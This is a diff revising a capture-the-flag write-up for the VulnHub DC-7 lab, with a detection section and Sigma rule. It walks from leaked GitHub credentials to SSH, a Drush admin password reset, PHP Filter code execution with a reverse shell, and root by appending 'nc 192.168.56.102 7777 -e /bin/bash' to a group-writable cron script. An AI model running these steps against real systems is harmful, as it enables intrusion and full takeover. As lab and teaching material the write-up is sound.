@@ -1,10 +1,10 @@
 ---
-title: "VulnHub DC-7: Drupal Drush Shell to Root via a www-data-Writable Cron Script"
-attack: [T1595.001, T1190, T1552.001, T1078, T1059.004, T1053.003, T1068]
-tools: [arp-scan, nmap, git, drush, netcat, msfvenom]
+title: "DC-7: Drupal Drush Shell to Root via a www-data-Writable Cron Script"
+attack: [T1595.001, T1593.003, T1552.001, T1078, T1098, T1505.003, T1059.004, T1053.003]
+tools: [netdiscover, Nmap, GitHub, SSH, Drush, netcat, msfvenom]
 ---
 
-# VulnHub DC-7: Drupal Drush Shell to Root via a www-data-Writable Cron Script
+# DC-7: Drupal Drush Shell to Root via a www-data-Writable Cron Script
 
 ## Objective
 
@@ -14,83 +14,52 @@ box, way outside the box."
 
 ## What I did
 
-1. Host discovery and a full scan:
+1. Found the target with a netdiscover ARP scan, added `192.168.56.119 dc7` to `/etc/hosts` and ran a service scan (`-A` covers Nmap's 1,000 most common ports):
    ```
-   arp-scan -l
    nmap -A dc7
    ```
-   Two ports: 22/tcp (OpenSSH 7.4p1) and 80/tcp (Apache 2.4.25, Drupal 8). Added
-   `192.168.56.119 dc7` to `/etc/hosts`.
+   Two ports: 22 (OpenSSH 7.4p1) and 80 (Apache 2.4.25, Drupal 8).
 
-2. The homepage repeated the "think outside the box" hint and credited a Twitter handle,
-   `@DC7USER`, in the footer — a direct pointer to look outside the web app itself for the initial
-   foothold rather than attacking Drupal directly.
+2. The home page repeated the "outside the box" hint, and its footer credited `@DC7USER`. I took that as a pointer to look outside the web application.
 
-3. The same handle's public GitHub account hosts a repository, `staffdb`, containing a set of PHP
-   scripts for a staff database — including `config.php`, committed in plain text with a MySQL
-   username and password for a `Staff` database on `localhost`.
+3. The GitHub account `Dc7User` has a public repository, `staffdb`, with the PHP code for a staff database. Its `config.php` contains a database username (`dc7user`) and password in plain text.
 
-4. That same password, reused, worked for SSH as the `dc7user` account on the box itself —
-   confirming the credential-reuse pattern the box's hint was steering toward (GitHub
-   reconnaissance, not brute forcing).
+4. The same username and password worked for SSH on the box, so no exploit was needed for the first login.
 
-5. Basic enumeration as `dc7user`: a mail file (`mbox`) recorded a cron job running
-   `/opt/scripts/backups.sh` as root, which performs a Drupal database dump via `drush` and GPG-
-   encrypts it. `ls -la` also showed a `backups/` directory, confirming Drush (Drupal's CLI tool)
-   is installed and configured for this site.
+5. Basic enumeration as `dc7user`: the `mbox` file held mail from root's cron job, `/opt/scripts/backups.sh`. The two messages in my screenshot are 15 minutes apart. The script uses Drush (Drupal's command-line tool) to dump the site's database, archives the site and encrypts both files with GPG.
 
-6. Drush's `user-password` command can reset **any** Drupal user's password without knowing the
-   old one, as long as the invoking OS user has filesystem/database access to the Drupal
-   install — which `dc7user` does:
+6. Drush's `user-password` command can reset any Drupal user's password without knowing the old one, as long as the account running it can read the site's settings. `dc7user` could:
    ```
    cd /var/www/html
    drush user-password admin --password=<new password>
    ```
-   This reset the Drupal `admin` account's password directly from the command line.
 
-7. Logged into Drupal's `/user/1` admin account with the new password. As an admin, enabled the
-   core **PHP Filter** module (present but disabled by default) under **Extend**, which lets any
-   content node execute embedded PHP when rendered with that text format.
+7. Logged in to Drupal as `admin` with the new password. Drupal 8 no longer includes the **PHP Filter** module, so I downloaded release 8.x-1.0 from drupal.org, uploaded it through **Extend > Install new module** and enabled it. It lets a page run PHP code stored in its content.
 
-8. Created a new **Basic page** node using the PHP Filter text format, embedding a PHP reverse-
-   shell payload (the standard pentestmonkey `php-reverse-shell.php`, IP/port pointed at my Kali
-   box) as the page body, and saved/viewed it to trigger execution.
+8. Created a **Basic page** with the PHP text format and the pentestmonkey `php-reverse-shell.php` as its body, set to call back to my Kali machine on port 4444.
 
-9. Caught the shell as `www-data`. Rather than rely on a single fragile netcat session, pivoted to
-   a `mkfifo`-based netcat bind using an `msfvenom`-generated raw payload
-   (`cmd/unix/reverse_netcat`) for a more stable second shell.
+9. Caught the shell as `www-data`. For a second shell I generated a one-line netcat payload with msfvenom (`cmd/unix/reverse_netcat`) and ran it from the first one, connecting back on port 8888.
 
-10. Enumeration as `www-data` found `/opt/scripts/backups.sh` — **world-writable**, owned by root,
-    and run by root via cron (confirmed by `cat /etc/crontab`, which runs `/etc/cron.hourly` and
-    related jobs as root). Since `www-data` can write to this root-run script directly, appended a
-    reverse-shell one-liner to it:
+10. `ls -la /opt/scripts/backups.sh` showed `-rwxrwxr-x 1 root www-data`: root owns the script, but the `www-data` group can write to it. Appended a reverse shell:
     ```
     echo "nc 192.168.56.102 7777 -e /bin/bash" >> /opt/scripts/backups.sh
     ```
 
-11. Started a listener and waited for the next cron run. The script executed as root, firing the
-    appended command and landing a root shell:
+11. Started a listener and waited for the next cron run. Root's cron job ran the script and connected back:
     ```
     nc -nvlp 7777
     id
     uid=0(root) gid=0(root) groups=0(root)
     ```
 
-12. Confirmed root: `cd /root && cat theflag.txt` — the box's own congratulations banner, no
-    `flag{}`-style token to capture.
+12. Read `/root/theflag.txt`, the box's own congratulations message.
 
 ## What I found
 
-- A publicly committed Git repository leaking plaintext database credentials for the application
-  — and those same credentials were reused for the box's own SSH account, turning an OSINT find
-  into direct shell access with no exploit required at all.
-- Drush's `user-password` command meant SSH access to the host was equivalent to full Drupal admin
-  access, with no need to touch Drupal's own authentication at all.
-- Drupal's PHP Filter module, once enabled, is intentional authenticated RCE by design — the same
-  pattern seen in other CMS "template editor" style features throughout this series.
-- `/opt/scripts/backups.sh` was writable by the web server's own low-privilege account
-  (`www-data`) while being executed by `cron` as root — a direct, no-exploit-needed path from a
-  web shell to root, entirely down to an overly permissive file mode on a root-run script.
+- A public repository leaked an application password, and the same password worked for SSH. That turned open-source research into direct access.
+- Any account that can run Drush against the site has full control of Drupal, so SSH access as `dc7user` was as good as a Drupal administrator login.
+- A Drupal administrator can install PHP Filter and run code. This is authenticated RCE by design.
+- `backups.sh` was writable by the web server's group while root's cron job ran it. One wrong file permission led straight from a web shell to root.
 
 ## How I found it
 
@@ -132,54 +101,44 @@ box, way outside the box."
 
 ## Detection
 
-- **Credential reuse from public source control:** this specific root cause (a leaked credential
-  in a public repo) isn't visible in the target's own logs at all — it's a supply-chain/OSINT
-  exposure that only a secrets-scanning tool on the repository itself (or a pre-commit hook) would
-  catch, before it ever reaches production.
-- **Drush password reset:** `drush user-password` run from a shell session by an account that
-  isn't the usual deploy/admin identity, especially shortly after an SSH login from an unfamiliar
-  source, is a strong anomaly signal — shell history / auditd command logging on the web host
-  catches this directly.
-- **PHP Filter RCE:** a non-admin-initiated node save containing `<?php` tags, or the
-  `php_filter` module itself being enabled outside a change window, are both detectable from
-  Drupal's own watchdog log (`dblog`) or a file-integrity baseline on which modules are expected
-  enabled.
-- **Reverse shell spawn:** `www-data` spawning a shell or `msfvenom`-staged payload — the same
-  process-tree signature as every other box in this series.
-- **www-data-writable, root-run cron script:** the real underlying issue. A periodic audit of
-  cron-invoked scripts' ownership *and* write permissions (anything root-run should never be
-  group/other-writable) would have caught this before exploitation. At runtime: any modification
-  to a cron-run script by a process running as the web server account, followed shortly after by
-  that script spawning a shell as root on its next scheduled run, is unambiguous.
+- **Leaked credentials:** the target can't log this. Secret scanning on the code repository, or a pre-commit hook, catches it before it is published.
+- **First SSH login:** a successful `dc7user` login from an address that has never used that account.
+- **Drush password reset:** `drush user-password` run by an account that doesn't normally administer the site, especially soon after an unusual login. Process logging with command lines records it.
+- **PHP Filter:** a new module installed or enabled outside a planned change. Drupal's own log records module changes.
+- **Reverse shell:** the web server process starting a shell or `nc`.
+- **Writable cron script:** check that every script run by root's cron jobs is writable only by root. At runtime, watch for changes to those scripts by the web server account.
 
-A minimal Sigma rule for the cron-script tamper:
+Example Sigma rule for the script change. The syntax has been checked with `sigma check`, but I haven't tested it against real logs.
 
 ```yaml
-title: Web Server Account Modifying a Root-Run Cron Script
+title: Cron Script Modified by a Web Server Account
+id: c031d21e-ec65-423e-ae17-e3321b6bde4f
 status: experimental
-description: Detects a write to a script referenced by cron, made by a low-privilege web
-    server account (e.g. www-data), which the script's next scheduled run would then execute
-    as the cron job's own user (often root).
+description: Detects a web server account writing to a cron location or to the folder of scripts that root's cron job runs.
+tags:
+    - attack.privilege-escalation
+    - attack.t1053.003
 logsource:
     category: file_event
     product: linux
 detection:
     selection:
-        TargetFilename|contains:
+        TargetFilename|startswith:
             - '/opt/scripts/'
             - '/etc/cron'
-        Image|endswith:
-            - '/sh'
-            - '/bash'
-            - '/php-fpm'
-            - '/apache2'
+            - '/var/spool/cron/'
+        User:
+            - 'www-data'
+            - 'apache'
+            - 'nginx'
     condition: selection
 falsepositives:
-    - Legitimate deployment automation running as the web account (should be rare and allow-listed)
+    - Deployment jobs that run as the web server account (should be rare; allow-list them)
 level: high
 ```
 
+The rule depends on the user, not on the program that wrote the file. `/opt/scripts/` is specific to this box, so replace it with wherever your own cron scripts live. My change appended to an existing file, and some sensors only log new files, so this needs telemetry that records changes, such as an auditd watch or file-integrity monitoring.
+
 ## Tools used
 
-arp-scan, nmap, a public GitHub repository (OSINT, no tool beyond a browser), ssh, Drush, the
-pentestmonkey `php-reverse-shell.php`, netcat, msfvenom.
+netdiscover, Nmap, a browser (GitHub and drupal.org), SSH, Drush, the pentestmonkey `php-reverse-shell.php`, netcat and msfvenom.
